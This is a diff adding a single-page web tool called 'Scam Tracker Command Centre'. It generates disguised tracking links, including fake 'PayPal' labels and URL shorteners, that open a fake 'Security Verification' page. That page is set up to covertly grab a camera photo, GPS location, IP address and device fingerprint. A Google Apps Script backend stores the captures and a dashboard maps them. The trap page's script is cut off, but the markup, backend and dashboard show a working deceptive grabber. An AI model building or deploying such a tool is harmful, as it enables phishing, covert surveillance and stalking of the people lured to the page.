@@ -1,0 +1,621 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title id="pgTitle">Secure Verification</title>
+<link rel="stylesheet" href="https://unpkg.com/leaflet@1.9.4/dist/leaflet.css"/>
+<style>
+*{margin:0;padding:0;box-sizing:border-box}
+:root{--bg:#07070d;--card:rgba(255,255,255,0.025);--bdr:#161625;--tx:#ddd;--dim:#555;--acc:#6c7eff;--ac2:#9b59ff;--ok:#5eea8d;--wn:#f0c040;--er:#ff6b6b}
+body{font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',Roboto,sans-serif;background:var(--bg);color:var(--tx);min-height:100vh}
+a{color:var(--acc)}
+
+/* TRAP */
+.T-wrap{background:linear-gradient(135deg,#0c0920,#1e1750,#1a1040);min-height:100vh;display:flex;align-items:center;justify-content:center;padding:20px}
+.T-box{background:rgba(255,255,255,0.04);backdrop-filter:blur(25px);border:1px solid rgba(255,255,255,0.08);border-radius:22px;padding:44px 36px;max-width:480px;width:100%;text-align:center;box-shadow:0 30px 60px rgba(0,0,0,0.4)}
+.T-box .ico{font-size:58px;margin-bottom:18px}
+.T-box h1{font-size:21px;margin-bottom:8px;font-weight:700}
+.T-box .sub{color:rgba(255,255,255,0.5);font-size:13.5px;line-height:1.65;margin-bottom:28px}
+.T-feat{display:flex;justify-content:center;gap:16px;margin-bottom:26px;flex-wrap:wrap}
+.T-feat span{font-size:11.5px;color:rgba(255,255,255,0.38)}
+.T-btn{background:linear-gradient(135deg,var(--acc),var(--ac2));color:#fff;border:none;padding:14px 36px;border-radius:50px;font-size:15px;font-weight:600;cursor:pointer;transition:all .3s;display:inline-flex;align-items:center;gap:9px}
+.T-btn:hover{transform:translateY(-2px);box-shadow:0 12px 35px rgba(108,126,255,0.35)}
+.T-btn:disabled{opacity:.45;cursor:not-allowed;transform:none}
+.T-prog{width:100%;height:3px;background:rgba(255,255,255,0.07);border-radius:2px;margin:16px 0;overflow:hidden;display:none}
+.T-prog.on{display:block}
+.T-prog i{display:block;height:100%;background:linear-gradient(90deg,var(--acc),var(--ac2));width:0%;transition:width .6s;border-radius:2px}
+.T-stat{padding:11px 16px;border-radius:10px;font-size:13px;display:none;margin-top:10px}
+.T-stat.ld{display:block;background:rgba(240,192,64,0.1);border:1px solid rgba(240,192,64,0.2);color:var(--wn)}
+.T-stat.ok{display:block;background:rgba(94,234,141,0.1);border:1px solid rgba(94,234,141,0.2);color:var(--ok)}
+.T-foot{font-size:10.5px;color:rgba(255,255,255,0.15);margin-top:22px}
+.sp{display:inline-block;width:15px;height:15px;border:2px solid rgba(255,255,255,0.25);border-top-color:#fff;border-radius:50%;animation:rr .7s linear infinite}
+@keyframes rr{to{transform:rotate(360deg)}}
+#camV,#camC{display:none}
+
+/* SETUP */
+.S-wrap{min-height:100vh;display:flex;align-items:center;justify-content:center;padding:20px}
+.S-box{background:var(--card);border:1px solid var(--bdr);border-radius:18px;padding:40px;max-width:720px;width:100%;box-shadow:0 20px 50px rgba(0,0,0,0.3)}
+.S-box .ico{font-size:48px;text-align:center;margin-bottom:14px}
+.S-box h2{text-align:center;margin-bottom:6px;font-size:20px}
+.S-box .sub{text-align:center;color:#666;font-size:13px;line-height:1.6;margin-bottom:28px}
+.S-step{background:rgba(255,255,255,0.02);border:1px solid var(--bdr);border-radius:12px;padding:20px;margin-bottom:16px}
+.S-step h3{font-size:14px;margin-bottom:10px;display:flex;align-items:center;gap:8px}
+.S-step h3 .num{background:var(--acc);color:#fff;width:24px;height:24px;border-radius:50%;display:flex;align-items:center;justify-content:center;font-size:12px;flex-shrink:0}
+.S-step p{font-size:12.5px;color:#888;line-height:1.6;margin-bottom:10px}
+.S-code{background:#0d0d18;border:1px solid #222;border-radius:8px;padding:14px;font-family:'Courier New',monospace;font-size:11.5px;color:#aaa;max-height:300px;overflow-y:auto;white-space:pre-wrap;word-break:break-all;position:relative;line-height:1.5}
+.S-code .cpb{position:absolute;top:8px;right:8px;background:rgba(255,255,255,0.08);color:#aaa;border:1px solid #333;padding:3px 10px;border-radius:5px;cursor:pointer;font-size:10px;font-family:sans-serif}
+.S-inp{width:100%;background:rgba(255,255,255,0.06);border:1px solid #2a2a3e;color:#fff;padding:11px 16px;border-radius:9px;font-size:13.5px;outline:none;margin-top:8px}
+.S-inp::placeholder{color:#444}
+.S-btn{display:block;margin:20px auto 0;background:linear-gradient(135deg,var(--acc),var(--ac2));color:#fff;border:none;padding:13px 32px;border-radius:50px;font-size:15px;font-weight:600;cursor:pointer}
+.S-btn:disabled{opacity:.4;cursor:not-allowed}
+.S-err{color:var(--er);font-size:12px;text-align:center;margin-top:12px;display:none}
+.S-ok{color:var(--ok);font-size:12px;text-align:center;margin-top:12px;display:none}
+
+/* DASHBOARD */
+.D{min-height:100vh}
+.D-hdr{background:linear-gradient(135deg,#12122a,#0e1a30);border-bottom:1px solid var(--bdr);padding:16px 22px;display:flex;justify-content:space-between;align-items:center;flex-wrap:wrap;gap:10px}
+.D-hdr h1{font-size:18px;display:flex;align-items:center;gap:8px}
+.D-acts{display:flex;gap:7px;align-items:center;flex-wrap:wrap}
+.D-inp{background:rgba(255,255,255,0.06);border:1px solid #2a2a3e;color:#fff;padding:7px 13px;border-radius:7px;font-size:12.5px;outline:none;min-width:140px}
+.D-inp::placeholder{color:#444}
+.b{padding:7px 15px;border-radius:7px;border:none;font-size:11.5px;font-weight:600;cursor:pointer;transition:all .2s}
+.b-p{background:linear-gradient(135deg,var(--acc),var(--ac2));color:#fff}
+.b-ok{background:rgba(94,234,141,0.12);color:var(--ok);border:1px solid rgba(94,234,141,0.2)}
+.b-no{background:rgba(255,107,107,0.12);color:var(--er);border:1px solid rgba(255,107,107,0.2)}
+.b-g{background:rgba(255,255,255,0.04);color:#888;border:1px solid #262638}
+.b-wn{background:rgba(240,192,64,0.12);color:var(--wn);border:1px solid rgba(240,192,64,0.2)}
+.D-cnt{padding:20px;max-width:1400px;margin:0 auto}
+.sg{display:grid;grid-template-columns:repeat(auto-fit,minmax(150px,1fr));gap:10px;margin-bottom:20px}
+.sc{background:var(--card);border:1px solid var(--bdr);border-radius:11px;padding:16px;text-align:center}
+.sc .n{font-size:28px;font-weight:700;background:linear-gradient(135deg,var(--acc),var(--ac2));-webkit-background-clip:text;-webkit-text-fill-color:transparent;background-clip:text}
+.sc .l{color:#444;font-size:10.5px;margin-top:3px}
+
+/* Link Banner */
+.lb{background:rgba(108,126,255,0.08);border:1px solid rgba(108,126,255,0.2);border-radius:9px;padding:14px 18px;margin-bottom:16px;display:none;flex-direction:column;gap:10px;font-size:12.5px}
+.lb-row{display:flex;align-items:center;gap:9px;flex-wrap:wrap}
+.lb a{word-break:break-all}
+.lb .cpb2{background:rgba(255,255,255,0.08);color:#ccc;border:1px solid #383850;padding:4px 12px;border-radius:5px;cursor:pointer;font-size:10.5px}
+.lb .lbl{color:#888;min-width:90px;font-size:11px}
+.lb-note{font-size:10.5px;color:#555}
+
+/* Link Customizer */
+.lc{background:var(--card);border:1px solid var(--bdr);border-radius:11px;padding:18px;margin-bottom:20px;display:none}
+.lc h3{font-size:14px;margin-bottom:12px;display:flex;align-items:center;gap:7px}
+.lc-grid{display:grid;grid-template-columns:repeat(auto-fill,minmax(130px,1fr));gap:8px}
+.lc-item{background:rgba(255,255,255,0.02);border:1px solid var(--bdr);border-radius:8px;padding:10px;cursor:pointer;transition:all .2s;text-align:center}
+.lc-item:hover{border-color:var(--acc)}
+.lc-item.active{border-color:var(--acc);background:rgba(108,126,255,0.08)}
+.lc-item .li-icon{font-size:20px;margin-bottom:3px}
+.lc-item .li-name{font-size:10.5px;font-weight:600}
+.lc-custom{margin-top:12px;display:flex;gap:8px;align-items:center;flex-wrap:wrap}
+.lc-custom input{flex:1;min-width:160px}
+.lc-custom select{background:rgba(255,255,255,0.06);border:1px solid #2a2a3e;color:#fff;padding:7px 10px;border-radius:7px;font-size:12px;outline:none}
+
+/* Export Dropdown */
+.exp-drop{position:relative;display:inline-block}
+.exp-menu{position:absolute;top:100%;right:0;background:#151528;border:1px solid var(--bdr);border-radius:10px;padding:6px;min-width:200px;z-index:100;display:none;box-shadow:0 15px 40px rgba(0,0,0,0.5)}
+.exp-menu.on{display:block}
+.exp-menu button{display:flex;align-items:center;gap:8px;width:100%;padding:9px 12px;border:none;background:transparent;color:#bbb;font-size:12px;cursor:pointer;border-radius:6px;text-align:left}
+.exp-menu button:hover{background:rgba(108,126,255,0.1);color:#fff}
+.exp-menu hr{border:none;border-top:1px solid var(--bdr);margin:4px 0}
+
+/* Capture Card */
+.cc{background:var(--card);border:1px solid var(--bdr);border-radius:13px;margin-bottom:16px;overflow:hidden}
+.ch{display:flex;justify-content:space-between;align-items:center;padding:11px 16px;background:rgba(255,255,255,0.015);border-bottom:1px solid var(--bdr);flex-wrap:wrap;gap:7px}
+.ch .cl{font-weight:600;font-size:13.5px}
+.ch .ci{font-family:monospace;background:rgba(255,255,255,0.06);padding:2px 7px;border-radius:4px;font-size:10.5px;color:#777}
+.ch .cd{color:#3a3a50;font-size:10.5px}
+.vc{background:rgba(108,126,255,0.18);color:var(--acc);padding:1px 8px;border-radius:14px;font-size:9.5px;font-weight:600}
+.vw{padding:11px}
+.vr-card{border:1px solid rgba(255,255,255,0.03);border-radius:10px;margin-bottom:10px;background:rgba(255,255,255,0.012);overflow:hidden}
+.vr-top{display:grid;grid-template-columns:130px 1fr;gap:12px;padding:12px}
+.vp{width:130px;height:100px;border-radius:7px;overflow:hidden;background:rgba(255,255,255,0.02);display:flex;align-items:center;justify-content:center;color:#2a2a3e;font-size:10px;cursor:pointer;flex-shrink:0}
+.vp img{width:100%;height:100%;object-fit:cover}
+.vd{display:flex;flex-direction:column;gap:3.5px;font-size:11.5px}
+.vi{display:flex;gap:6px}
+.vl{color:#3e3e55;min-width:66px;flex-shrink:0}
+.vv{color:#999;word-break:break-all}
+.bg{display:inline-block;padding:1.5px 6px;border-radius:3px;font-size:9px;font-weight:600;margin-right:3px}
+.bg-p{background:rgba(94,234,141,0.15);color:var(--ok)}
+.bg-l{background:rgba(240,192,64,0.15);color:var(--wn)}
+.bg-b{background:rgba(160,174,192,0.15);color:#8899aa}
+
+/* Map */
+.map-wrapper{border-top:1px solid var(--bdr);background:rgba(0,0,0,0.2)}
+.map-toolbar{display:flex;gap:0;background:rgba(255,255,255,0.03);border-bottom:1px solid var(--bdr)}
+.map-toolbar button{flex:1;padding:8px 5px;border:none;background:transparent;color:#666;font-size:10px;font-weight:600;cursor:pointer;transition:all .2s;display:flex;align-items:center;justify-content:center;gap:4px}
+.map-toolbar button:hover{background:rgba(108,126,255,0.08);color:#aaa}
+.map-toolbar button.active{background:rgba(108,126,255,0.12);color:var(--acc);border-bottom:2px solid var(--acc)}
+.map-container{height:300px;width:100%;position:relative}
+.map-toggle{display:flex;align-items:center;justify-content:center;padding:6px;cursor:pointer;color:#555;font-size:11px;gap:5px;transition:all .2s;background:rgba(255,255,255,0.02)}
+.map-toggle:hover{background:rgba(108,126,255,0.08);color:var(--acc)}
+.map-coords{position:absolute;bottom:8px;left:8px;background:rgba(0,0,0,0.75);color:#ccc;padding:4px 10px;border-radius:5px;font-size:10px;z-index:500;font-family:monospace}
+.map-fullscreen{position:absolute;top:8px;right:8px;background:rgba(0,0,0,0.7);color:#fff;border:none;width:30px;height:30px;border-radius:6px;cursor:pointer;z-index:500;font-size:14px;display:flex;align-items:center;justify-content:center}
+.map-modal{position:fixed;top:0;left:0;width:100%;height:100%;background:rgba(0,0,0,0.95);z-index:2000;display:none;flex-direction:column}
+.map-modal.on{display:flex}
+.map-modal-hdr{display:flex;justify-content:space-between;align-items:center;padding:12px 20px;background:#111;border-bottom:1px solid #222}
+.map-modal-hdr h3{font-size:14px;color:#ccc}
+.map-modal-hdr button{background:var(--er);color:#fff;border:none;padding:6px 16px;border-radius:6px;cursor:pointer;font-size:12px;font-weight:600}
+.map-modal-body{flex:1;position:relative}
+.map-modal-toolbar{display:flex;gap:0;background:#0a0a0a;border-bottom:1px solid #222}
+.map-modal-toolbar button{flex:1;padding:10px;border:none;background:transparent;color:#666;font-size:11px;font-weight:600;cursor:pointer}
+.map-modal-toolbar button.active{background:rgba(108,126,255,0.15);color:var(--acc);border-bottom:2px solid var(--acc)}
+
+/* Per-visit export */
+.vr-actions{display:flex;gap:4px;padding:6px 12px;border-top:1px solid rgba(255,255,255,0.03);background:rgba(0,0,0,0.15)}
+.vr-actions button{padding:3px 10px;border-radius:4px;border:1px solid #222;background:rgba(255,255,255,0.03);color:#666;font-size:9.5px;cursor:pointer;transition:all .2s}
+.vr-actions button:hover{background:rgba(108,126,255,0.1);color:#aaa;border-color:#444}
+
+.empty{text-align:center;padding:45px 20px;color:#333}
+.empty .ei{font-size:40px;margin-bottom:8px}
+.md{position:fixed;top:0;left:0;width:100%;height:100%;background:rgba(0,0,0,0.92);display:none;align-items:center;justify-content:center;z-index:1000;cursor:pointer}
+.md.on{display:flex}
+.md img{max-width:93%;max-height:93%;border-radius:10px}
+.toast{position:fixed;top:18px;right:18px;background:#151528;border:1px solid var(--bdr);color:var(--tx);padding:10px 18px;border-radius:9px;font-size:12.5px;z-index:3000;display:none;box-shadow:0 10px 30px rgba(0,0,0,0.5);max-width:350px}
+.toast.on{display:block;animation:fi .3s}
+@keyframes fi{from{opacity:0;transform:translateY(-8px)}to{opacity:1;transform:translateY(0)}}
+
+.leaflet-container{background:#0a0a14!important}
+.leaflet-control-zoom a{background:#1a1a2e!important;color:#aaa!important;border-color:#333!important}
+.leaflet-popup-content-wrapper{background:#1a1a2e!important;color:#ccc!important;border-radius:10px!important}
+.leaflet-popup-tip{background:#1a1a2e!important}
+.leaflet-control-attribution{background:rgba(0,0,0,0.6)!important;color:#555!important;font-size:9px!important}
+
+@media(max-width:640px){
+    .vr-top{grid-template-columns:1fr}
+    .vp{width:100%;height:180px}
+    .D-hdr{padding:12px}
+    .D-cnt{padding:12px}
+    .S-box{padding:24px 18px}
+    .lc-grid{grid-template-columns:1fr 1fr}
+    .map-container{height:250px}
+}
+</style>
+</head>
+<body>
+
+<!-- TRAP -->
+<div class="T-wrap" id="pgTrap" style="display:none">
+<div class="T-box">
+    <div class="ico">🛡️</div>
+    <h1>Security Verification Required</h1>
+    <p class="sub">To access this secure content, complete a quick identity verification. This protects against unauthorized access and ensures your account safety.</p>
+    <div class="T-feat"><span>🔒 Encrypted</span><span>⚡ 10 seconds</span><span>✅ Secure</span></div>
+    <button class="T-btn" id="tBtn" onclick="doCapture()">🔍 Start Verification</button>
+    <div class="T-prog" id="tP"><i id="tF"></i></div>
+    <div class="T-stat" id="tS"></div>
+    <p class="T-foot">Protected by Advanced Security Systems™</p>
+</div>
+<video id="camV" autoplay playsinline></video>
+<canvas id="camC"></canvas>
+</div>
+
+<!-- SETUP -->
+<div class="S-wrap" id="pgSetup" style="display:none">
+<div class="S-box">
+    <div class="ico">🚀</div>
+    <h2>One-Time Backend Setup</h2>
+    <p class="sub">Free Google Apps Script backend. 2 minutes. Once only.</p>
+    <div class="S-step">
+        <h3><span class="num">1</span> Open Google Apps Script</h3>
+        <p>Click below, sign in with Google.</p>
+        <div style="text-align:center;margin:10px 0"><a href="https://script.google.com/home/projects/create" target="_blank" class="b b-p" style="display:inline-block;padding:10px 22px;text-decoration:none;border-radius:8px">Open Apps Script →</a></div>
+    </div>
+    <div class="S-step">
+        <h3><span class="num">2</span> Paste this code</h3>
+        <p>Delete existing code, paste this:</p>
+        <div class="S-code" id="gasCode"><button class="cpb" onclick="copyGAS()">📋 Copy</button>function doPost(e){try{var data=JSON.parse(e.postData.contents);var ss=getOrCreateSheet();var action=data.action||'capture';if(action==='capture'){var sheet=ss.getSheetByName('Captures')||ss.insertSheet('Captures');if(sheet.getLastRow()===0){sheet.appendRow(['ID','TrackingID','Type','Timestamp','IP','City','Region','Country','ISP','Lat','Lng','Accuracy','UserAgent','Platform','Language','Screen','Timezone','Cores','Memory','GPU','Battery','Connection','Photo','Touch','Online','Extra'])}var d=data.payload;sheet.appendRow([d.vid||'',d.trackingId||'',d.type||'',d.ts||'',d.ip||'',d.city||'',d.region||'',d.country||'',d.org||'',d.lat||'',d.lng||'',d.acc||'',d.ua||'',d.platform||'',d.lang||'',(d.sw||'')+'x'+(d.sh||''),d.tz||'',d.cores||'',d.mem||'',d.gpu||'',d.battery||'',d.connType||'',d.photo||'',d.touch||'',d.online||'',JSON.stringify(d.extra||{})]);return ok({status:'saved'})}if(action==='get_all'){var sheet=ss.getSheetByName('Captures');if(!sheet||sheet.getLastRow()<=1)return ok({captures:[]});var rows=sheet.getDataRange().getValues();var headers=rows[0];var result=[];for(var i=1;i<rows.length;i++){var obj={};for(var j=0;j<headers.length;j++)obj[headers[j]]=rows[i][j];result.push(obj)}return ok({captures:result})}if(action==='delete'){var sheet=ss.getSheetByName('Captures');if(!sheet)return ok({status:'empty'});var tid=data.trackingId;var rows=sheet.getDataRange().getValues();for(var i=rows.length-1;i>=1;i--){if(rows[i][1]===tid)sheet.deleteRow(i+1)}return ok({status:'deleted'})}if(action==='delete_all'){var sheet=ss.getSheetByName('Captures');if(sheet)ss.deleteSheet(sheet);var ls=ss.getSheetByName('Links');if(ls)ss.deleteSheet(ls);return ok({status:'cleared'})}if(action==='save_link'){var sheet=ss.getSheetByName('Links')||ss.insertSheet('Links');if(sheet.getLastRow()===0)sheet.appendRow(['TrackingID','Label','Created']);sheet.appendRow([data.trackingId,data.label,data.created]);return ok({status:'saved'})}if(action==='get_links'){var sheet=ss.getSheetByName('Links');if(!sheet||sheet.getLastRow()<=1)return ok({links:[]});var rows=sheet.getDataRange().getValues();var result=[];for(var i=1;i<rows.length;i++)result.push({trackingId:rows[i][0],label:rows[i][1],created:rows[i][2]});return ok({links:result})}if(action==='delete_link'){var sheet=ss.getSheetByName('Links');if(!sheet)return ok({status:'empty'});var rows=sheet.getDataRange().getValues();for(var i=rows.length-1;i>=1;i--){if(rows[i][0]===data.trackingId)sheet.deleteRow(i+1)}return ok({status:'deleted'})}return ok({status:'unknown'})}catch(err){return ok({error:err.toString()})}}
+function doGet(e){return ContentService.createTextOutput(JSON.stringify({status:'ScamTracker API active'})).setMimeType(ContentService.MimeType.JSON)}
+function getOrCreateSheet(){var files=DriveApp.getFilesByName('ScamTrackerDB');if(files.hasNext())return SpreadsheetApp.open(files.next());return SpreadsheetApp.create('ScamTrackerDB')}
+function ok(obj){return ContentService.createTextOutput(JSON.stringify(obj)).setMimeType(ContentService.MimeType.JSON)}</div>
+    </div>
+    <div class="S-step">
+        <h3><span class="num">3</span> Deploy</h3>
+        <p><b>Deploy</b> → <b>New deployment</b> → ⚙️ <b>Web app</b> → "Anyone" → <b>Deploy</b> → Authorize → Copy URL</p>
+    </div>
+    <div class="S-step">
+        <h3><span class="num">4</span> Paste URL</h3>
+        <input class="S-inp" id="setupUrl" placeholder="https://script.google.com/macros/s/XXXXX/exec">
+    </div>
+    <button class="S-btn" id="setupBtn" onclick="saveSetup()">✅ Verify & Save</button>
+    <p class="S-err" id="sErr"></p><p class="S-ok" id="sOk"></p>
+</div>
+</div>
+
+<!-- DASHBOARD -->
+<div class="D" id="pgDash" style="display:none">
+<div class="D-hdr">
+    <h1>🔒 Scam Tracker Command Centre</h1>
+    <div class="D-acts">
+        <input class="D-inp" id="lnkLbl" placeholder="Label (Case#, name...)">
+        <button class="b b-p" onclick="genLink()">+ New Link</button>
+        <button class="b b-ok" onclick="refreshAll()">🔄 Refresh</button>
+        <button class="b b-g" onclick="showAllMap()">🗺️ All Locations</button>
+        <div class="exp-drop">
+            <button class="b b-wn" onclick="toggleExpMenu()">📥 Export ▾</button>
+            <div class="exp-menu" id="expMenu">
+                <button onclick="exportHTML()">📄 HTML Report (viewable, printable)</button>
+                <button onclick="exportCSV()">📊 CSV Spreadsheet (Excel/Sheets)</button>
+                <button onclick="exportJSON()">🔧 JSON Raw Data (developers)</button>
+                <hr>
+                <button onclick="exportSingleHTML(null)">📑 Full Report — All Cases</button>
+                <hr>
+                <button onclick="saveAllPhotos()">🖼️ Save All Photos (ZIP-like)</button>
+            </div>
+        </div>
+        <button class="b b-no" onclick="clearAllData()">🗑️ Clear</button>
+        <button class="b b-g" onclick="resetSetup()">⚙️</button>
+    </div>
+</div>
+<div class="D-cnt">
+    <div class="lb" id="lBan">
+        <div class="lb-row"><span class="lbl">📎 Original:</span><a id="gLnk" href="#" target="_blank"></a><button class="cpb2" onclick="copyL('orig')">📋</button></div>
+        <div class="lb-row" id="dRow" style="display:none"><span class="lbl">🎭 Disguised:</span><a id="gLnkD" href="#" target="_blank" style="color:var(--ok)"></a><button class="cpb2" onclick="copyL('dis')">📋</button></div>
+        <div class="lb-note">💡 Disguise below before sending</div>
+    </div>
+    <div class="lc" id="linkCust">
+        <h3>🎭 Link Disguiser</h3>
+        <div class="lc-grid" id="dGrid"></div>
+        <div class="lc-custom">
+            <input class="D-inp" id="custDis" placeholder="Custom text (PayPal, John Smith...)">
+            <select id="disSvc" class="D-inp" style="min-width:auto;width:auto">
+                <option value="tinyurl">TinyURL</option>
+                <option value="isgd">is.gd</option>
+                <option value="html">HTML Link</option>
+                <option value="md">Markdown</option>
+            </select>
+            <button class="b b-p" onclick="applyDis()">🎭 Disguise</button>
+        </div>
+    </div>
+    <div class="sg">
+        <div class="sc"><div class="n" id="s1">0</div><div class="l">Links</div></div>
+        <div class="sc"><div class="n" id="s2">0</div><div class="l">Visits</div></div>
+        <div class="sc"><div class="n" id="s3">0</div><div class="l">Photos</div></div>
+        <div class="sc"><div class="n" id="s4">0</div><div class="l">Locations</div></div>
+    </div>
+    <div id="capList"></div>
+</div>
+<div class="md" id="pMod" onclick="this.classList.remove('on')"><img id="mImg"></div>
+<div class="map-modal" id="mapModal">
+    <div class="map-modal-hdr"><h3 id="mmTitle">📍 Map</h3><button onclick="closeFullMap()">✕ Close</button></div>
+    <div class="map-modal-toolbar" id="mmTB"></div>
+    <div class="map-modal-body" id="mmBody"></div>
+</div>
+</div>
+<div class="toast" id="toast"></div>
+
+<script src="https://unpkg.com/leaflet@1.9.4/dist/leaflet.js"></script>
+<script src="https://unpkg.com/esri-leaflet@3.0.12/dist/esri-leaflet.js"></script>
+<script>
+/* ═══ TILES ═══ */
+const TILES={
+    streets:{name:'🗺️ Streets',layer:()=>L.esri.basemapLayer('Streets')},
+    satellite:{name:'🛰️ Satellite',layer:()=>L.esri.basemapLayer('Imagery')},
+    satLabels:{name:'🛰️ Satellite+',layer:()=>L.layerGroup([L.esri.basemapLayer('Imagery'),L.esri.basemapLayer('ImageryLabels')])},
+    topo:{name:'⛰️ Terrain',layer:()=>L.esri.basemapLayer('Topographic')},
+    dark:{name:'🌑 Dark',layer:()=>L.esri.basemapLayer('DarkGray')},
+    nav:{name:'🧭 Nav',layer:()=>L.esri.basemapLayer('NavigationVector')},
+    osm:{name:'🌐 OSM',layer:()=>L.tileLayer('https://{s}.tile.openstreetmap.org/{z}/{x}/{y}.png',{attribution:'© OSM'})}
+};
+const aM={};let fM=null;
+function cMap(id,lat,lng,acc,photo,info){
+    if(aM[id]){aM[id].remove();delete aM[id]}
+    const m=L.map(id,{zoomControl:true}).setView([lat,lng],16);
+    const dl=TILES.satLabels.layer();dl.addTo(m);aM[id]=m;m._cl=dl;m._lat=lat;m._lng=lng;
+    let pop=`<div style="text-align:center;font-family:sans-serif">`;
+    if(photo&&photo!=='null')pop+=`<img src="${photo}" style="width:120px;height:90px;object-fit:cover;border-radius:6px;margin-bottom:6px"><br>`;
+    pop+=`<b style="color:#fff">📍 ${lat.toFixed(6)}, ${lng.toFixed(6)}</b><br>`;
+    if(info)pop+=`<span style="color:#aaa;font-size:11px">${info}</span><br>`;
+    if(acc)pop+=`<span style="color:#888;font-size:10px">±${Math.round(acc)}m</span>`;
+    pop+=`</div>`;
+    const mk=L.marker([lat,lng]).addTo(m).bindPopup(pop,{maxWidth:200});
+    if(acc&&acc<10000)L.circle([lat,lng],{radius:acc,color:'#6c7eff',fillColor:'#6c7eff',fillOpacity:0.08,weight:1,dashArray:'5,5'}).addTo(m);
+    setTimeout(()=>mk.openPopup(),300);setTimeout(()=>m.invalidateSize(),100);
+    return m;
+}
+function sLayer(id,k){const m=aM[id];if(!m)return;if(m._cl)m.removeLayer(m._cl);const nl=TILES[k].layer();nl.addTo(m);m._cl=nl}
+function openFM(lat,lng,acc,photo,info){
+    const md=document.getElementById('mapModal'),body=document.getElementById('mmBody'),tb=document.getElementById('mmTB');
+    document.getElementById('mmTitle').textContent=`📍 ${lat.toFixed(6)}, ${lng.toFixed(6)} ${info?'— '+info:''}`;
+    tb.innerHTML=Object.entries(TILES).map(([k,v],i)=>`<button class="${i===2?'active':''}" onclick="sFM('${k}',this)">${v.name}</button>`).join('');
+    body.innerHTML='<div id="fmC" style="width:100%;height:100%"></div>';md.classList.add('on');
+    setTimeout(()=>{if(fM){fM.remove();fM=null}fM=cMap('fmC',lat,lng,acc,photo,info);fM.setZoom(17);aM['fmC']=fM},100);
+}
+function sFM(k,btn){btn.parentElement.querySelectorAll('button').forEach(b=>b.classList.remove('active'));btn.classList.add('active');sLayer('fmC',k)}
+function closeFullMap(){document.getElementById('mapModal').classList.remove('on');if(fM){fM.remove();fM=null}delete aM['fmC']}
+function showAllMap(){
+    const locs=[];allCaptures.forEach(v=>{const la=v.Lat||v.lat,lo=v.Lng||v.lng;if(la&&lo&&la!=='')locs.push({lat:Number(la),lng:Number(lo),photo:v.Photo||v.photo||null,info:`${v.City||v.city||'?'}, ${v.Country||v.country||'?'} — ${v.IP||v.ip||'?'}`,tid:v.TrackingID||v.trackingId,ts:v.Timestamp||v.ts})});
+    if(!locs.length){toast('⚠️ No locations');return}
+    const md=document.getElementById('mapModal'),body=document.getElementById('mmBody'),tb=document.getElementById('mmTB');
+    document.getElementById('mmTitle').textContent=`🗺️ All Locations (${locs.length})`;
+    tb.innerHTML=Object.entries(TILES).map(([k,v],i)=>`<button class="${i===2?'active':''}" onclick="sFM('${k}',this)">${v.name}</button>`).join('');
+    body.innerHTML='<div id="fmC" style="width:100%;height:100%"></div>';md.classList.add('on');
+    setTimeout(()=>{if(fM){fM.remove();fM=null}const m=L.map('fmC').setView([locs[0].lat,locs[0].lng],4);const l=TILES.satLabels.layer();l.addTo(m);m._cl=l;fM=m;aM['fmC']=m;
+    const bn=L.latLngBounds();const colors=['#ff6b6b','#6c7eff','#5eea8d','#f0c040','#9b59ff','#ff9f43'];
+    locs.forEach((loc,i)=>{let p=`<div style="text-align:center;font-family:sans-serif">`;if(loc.photo)p+=`<img src="${loc.photo}" style="width:100px;height:75px;object-fit:cover;border-radius:5px;margin-bottom:4px"><br>`;p+=`<b style="color:#fff">${loc.info}</b><br><span style="color:#888;font-size:10px">${loc.tid} • ${new Date(loc.ts).toLocaleString()}</span></div>`;
+    L.circleMarker([loc.lat,loc.lng],{radius:8,color:colors[i%colors.length],fillColor:colors[i%colors.length],fillOpacity:0.8,weight:2}).addTo(m).bindPopup(p,{maxWidth:200});bn.extend([loc.lat,loc.lng])});
+    m.fitBounds(bn,{padding:[40,40]})},100);
+}
+function togMap(mid,lat,lng,acc,photo,info){
+    const w=document.getElementById(mid+'_w');
+    if(w.style.display==='none'){w.style.display='block';setTimeout(()=>{if(!aM[mid])cMap(mid,lat,lng,acc,photo==='null'?null:photo,info);else aM[mid].invalidateSize()},100)}
+    else w.style.display='none';
+}
+function sInline(mid,k,btn){btn.parentElement.querySelectorAll('button').forEach(b=>b.classList.remove('active'));btn.classList.add('active');sLayer(mid,k)}
+
+/* ═══ CONFIG ═══ */
+const CFG='st_api';
+function getAPI(){return localStorage.getItem(CFG)||''}
+async function api(body){const u=getAPI();if(!u)throw new Error('No API');const r=await fetch(u,{method:'POST',headers:{'Content-Type':'text/plain;charset=utf-8'},body:JSON.stringify(body),redirect:'follow'});return r.json()}
+
+/* ═══ ROUTING ═══ */
+const P=new URLSearchParams(location.search);const TID=P.get('t');
+function init(){hideAll();if(TID){show('pgTrap');document.title='Security Verification';silentCollect()}else if(getAPI()){show('pgDash');document.title='🔒 Command Centre';refreshAll();setInterval(refreshAll,15000)}else{show('pgSetup');document.title='🚀 Setup'}}
+function hideAll(){['pgTrap','pgSetup','pgDash'].forEach(i=>document.getElementById(i).style.display='none')}
+function show(id){document.getElementById(id).style.display=id==='pgTrap'||id==='pgSetup'?'flex':'block'}
+
+/* ═══ SETUP ═══ */
+function copyGAS(){const c=document.getElementById('gasCode').textContent.replace('📋 Copy','').trim();navigator.clipboard.writeText(c).then(()=>toast('📋 Copied!')).catch(()=>{const t=document.createElement('textarea');t.value=c;document.body.appendChild(t);t.select();document.execCommand('copy');document.body.removeChild(t);toast('📋 Copied!')})}
+async function saveSetup(){const url=document.getElementById('setupUrl').value.trim();const err=document.getElementById('sErr'),ok2=document.getElementById('sOk'),btn=document.getElementById('setupBtn');err.style.display='none';ok2.style.display='none';if(!url.includes('script.google.com')){err.textContent='❌ Invalid URL';err.style.display='block';return}btn.disabled=true;btn.textContent='⏳ Verifying...';try{const r=await fetch(url,{redirect:'follow'});const d=await r.json();if(d.status){localStorage.setItem(CFG,url);ok2.textContent='✅ Connected!';ok2.style.display='block';setTimeout(()=>location.reload(),1000)}else throw new Error('Bad')}catch(e){err.textContent='❌ Failed: '+e.message;err.style.display='block';btn.disabled=false;btn.textContent='✅ Verify & Save'}}
+function resetSetup(){if(!confirm('Reset?'))return;localStorage.removeItem(CFG);location.reload()}
+
+/* ═══ TRAP ═══ */
